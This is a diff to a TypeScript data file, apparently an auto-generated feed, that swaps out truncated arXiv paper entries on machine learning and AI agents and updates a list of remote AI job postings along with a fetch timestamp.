-      "Kuntal Ghosh",
-      "Christopher Knight",
-      "Emine Kucukbenli",
-      "Gregory A. Voth"
-    ],
-    "summary": "Foundation machine learned interatomic potentials (FMLIPs) may provide for transferable and accurate simulations of complex chemical systems where polarization, charge transfer, and bond rearrangements can be important. Their ability to faithfully reproduce the competing many-body interactions that govern liquid water is crucial for their application to condensed phase aqueous simulation, and a test of FMLIP capability in its own right. We benchmark here a number of frontier FMLIPs against experiment, established water potentials, and coupled-cluster energies, while examining thermodynamics, liquid structure, transport, and collective orientational correlations. Agreement with experiment varies substantially across observables: several models predict overly dense liquids with reduced tetra",
-    "link": "http://arxiv.org/abs/2612.31292v1",
-    "publishedAt": "2026-12-18",
-    "categories": [
-      "physics.chem-ph",
-      "cs.LG"
-    ]
-  },
-  {
-    "id": "arxiv-2612.31290v1",
-    "title": "Polynomial-Time Handovers from Strict and Degenerate Saddles to Local Polyak-Lojasiewicz Basins in Deep Learning",
-    "authors": [
-      "Arunselvan Ramaswamy",
-      "Parav Solanki"
-    ],
-    "summary": "Training deep neural networks requires navigating complex non-convex loss landscapes shaped by the geometry of the mountain pass theorem. While extensive literature addresses escaping strict saddle points via first- and second-order methods, Anandkumar and Ge established that deterministic lower-order information is fundamentally insufficient to escape higher-order degenerate saddles. Furthermore, existing escape guarantees rarely address the risk of sliding back into unstable saddle regions post-escape. In this paper, we provide an end-to-end theoretical analysis of stochastic gradient descent driven by Fischer Information Matrix--scaled anisotropic additive noise. We prove expected polynomial-time escape from both strict and degenerate saddle points. We formalize a structural \\textit{han",
-    "link": "http://arxiv.org/abs/2612.31290v1",
-    "publishedAt": "2026-12-18",
-    "categories": [
-      "cs.LG"
-    ]
-  },
-  {
-    "id": "arxiv-2612.31275v1",
-    "title": "QuotaAccept: Exact and Optimal Sequential Verification for Multi-Candidate Speculative Decoding",
-    "authors": [
-      "Zhi-Kai Chen",
-      "Mo-Han Ding",
-      "Wen-Hao Guo",
-      "De-Chuan Zhan",
-      "Han-Jia Ye"
-    ],
-    "summary": "Autoregressive decoding generates one token at a time, limiting the speed of language model inference. In speculative decoding, a smaller model drafts tokens, and the target model verifies them in parallel. Acceptance and correction rules preserve the target distribution. In multi-candidate speculative decoding, the draft model independently samples a group of candidates for the next token, and accepting any one of them lets decoding continue along its draft branch. We aim to maximize the probability that at least one candidate in this group is accepted when the verifier must decide on each candidate before inspecting the next. Considering all candidates jointly can require solving a multidimensional convex optimization problem at each new prefix, eroding the gains from accepting more toke",
-    "link": "http://arxiv.org/abs/2612.31275v1",
-    "publishedAt": "2026-12-18",
-    "categories": [
-      "cs.AI"
-    ]
-  },
-  {
-    "id": "arxiv-2612.31265v1",
-    "title": "Decentralized Agent Swarms: How Do Agents Communicate and Coordinate?",
-    "authors": [
-      "Haizhou Shi",
-      "Srijan Bansal",
-      "Zeyu Liu",
-      "Shrey Pandit",
-      "Yiran Zhao",
-      "Yang Li",
-      "Jiayu Wang",
-      "Shafiq Joty",
-      "Semih Yavuz"
-    ],
-    "summary": "Agent swarms promise to scale inference-time compute through parallel exploration, mutual verification, and cumulative collaboration. Yet it remains unclear when swarms outperform individual agents, and which design choices enable effective collaboration. We systematically disentangle communication, workspace, and integration mechanisms across swarms of up to eight coding agents, two frontier and two open-weight models, five benchmarks, and two harnesses. We find that increased parallel activity does not necessarily translate into cumulative progress. Agents concurrently verify peers' work in fewer than 9% of tasks and produce competing file versions in up to 77%, yet build on the winning version in at most 21% of cases. Swarm gains depend on task headroom beyond a single worker: eight wor",
-    "link": "http://arxiv.org/abs/2612.31265v1",
-    "publishedAt": "2026-12-18",
-    "categories": [
       "cs.AI",
-      "cs.LG",
-      "cs.MA"
-    ]
-  },
-  {
-    "id": "arxiv-2612.31262v1",
-    "title": "PrimePCB: Can Autonomous Agents Achieve Physical Design Closure for Circuit Boards?",
-    "authors": [
-      "Shangxu Ren",
-      "Qiguang Chen",
-      "Yao Lai",
-      "Jinhao Liu",
-      "Liangbo Lei",
-      "Ethan Qin",
-      "Carl Che",
-      "Fanqing Meng",
-      "Mengkang Hu"
-    ],
-    "summary": "While autonomous agents increasingly master software code and symbolic reasoning, synthesizing physical hardware remains an uncrossed chasm. Real-world printed circuit boards (PCBs) require agents to jointly navigate discrete spatial placement and continuous topological routing under unforgiving multi-physics constraints; yet prior benchmarks freeze components at human coordinates or evaluate 2D routing in isolation, obscuring how spatial layouts dictate pin escape, dynamic signal return, and 3-D packaging. To bridge this gap, we present PrimePCB, a benchmark derived from real-world open hardware that challenges agents to place and route unrouted, scrambled boards from scratch under strict conjunctive acceptance across four pillars: manufacturing (Builds), dynamic electrical SPICE (Works),",
-    "link": "http://arxiv.org/abs/2612.31262v1",
-    "publishedAt": "2026-12-18",
-    "categories": [
-      "cs.AI"
+      "cs.CL",
+      "cs.LG"
     ]
   }
 ];
 
 export const generatedJobs: JobPosting[] = [
+  {
+    "id": "job-remoteok-1139352",
+    "title": "Sr. Director, Technical Program Management - AI Systems (Remote)",
+    "company": "CrowdStrike",
+    "category": "hybrid_ai",
+    "responsibilities": [
+      "As a global leader in cybersecurity, CrowdStrike protects the people, processes and technologies that drive modern organizations",
+      "Since 2011, our mission hasnât changed â weâre here to stop breaches, and weâve redefined modern security with the worldâs most advanced AI-native platform"
+    ],
+    "skills": [
+      "LLM",
+      "RAG",
+      "Agent"
+    ],
+    "location": "US Only",
+    "source": "company_career",
+    "sourceUrl": "https://remoteOK.com/remote-jobs/remote-sr-director-technical-program-management-ai-systems-remote-crowdstrike-1139352",
+    "postedAt": "2026-12-21",
+    "isNew": true
+  },
+  {
+    "id": "job-remoteok-1139344",
+    "title": "Sr. Machine Learning Scientist (R14403)",
+    "company": "Oportun",
+    "category": "hybrid_ai",
+    "responsibilities": [
+      "Who We Are Oportun (Nasdaq: OPRT) is a mission-driven financial services company that puts its members' financial goals within reach",
+      "With intelligent borrowing, savings, and budgeting capabilities, Oportun empowers members with the confidence to build a better financial future",
+      "Since inception, Opo"
+    ],
+    "skills": [
+      "RAG",
+      "AWS"
+    ],
+    "location": "Asia",
+    "source": "company_career",
+    "sourceUrl": "https://remoteOK.com/remote-jobs/remote-sr-machine-learning-scientist-r14403-oportun-1139344",
+    "postedAt": "2026-12-21",
+    "isNew": true
+  },
   {
     "id": "job-remoteok-1139332",
     "title": "Senior Manager, Product Design - AI",
@@ -997,27 +1033,7 @@ export const generatedJobs: JobPosting[] = [
     "sourceUrl": "https://remoteOK.com/remote-jobs/remote-ai-business-architect-global-performance-solutions-guidewire-1139100",
     "postedAt": "2026-12-17",
     "isNew": true
-  },
-  {
-    "id": "job-remoteok-1139067",
-    "title": "Agentic Growth & Conversion Specialist (Remote)",
-    "company": "Decile Group",
-    "category": "hybrid_ai",
-    "responsibilities": [
-      "Decile Group ( https://decilegroup.com ) is transforming venture capital into a force for good in the world",
-      "We are working to launch 10,000 next-generation venture capital firms by 2030, fundamentally changing the face of venture capital",
-      "Â Scam Warning VC Lab and Decile Group never conduct hiring"
-    ],
-    "skills": [
-      "LLM",
-      "Agent"
-    ],
-    "location": "US Only",
-    "source": "company_career",
-    "sourceUrl": "https://remoteOK.com/remote-jobs/remote-agentic-growth-conversion-specialist-remote-decile-group-1139067",
-    "postedAt": "2026-12-17",
-    "isNew": true
   }
 ];
 
-export const dataFetchedAt = '2026-12-21T23:59:56.301Z';
+export const dataFetchedAt = '2026-12-22T06:30:06.657Z';
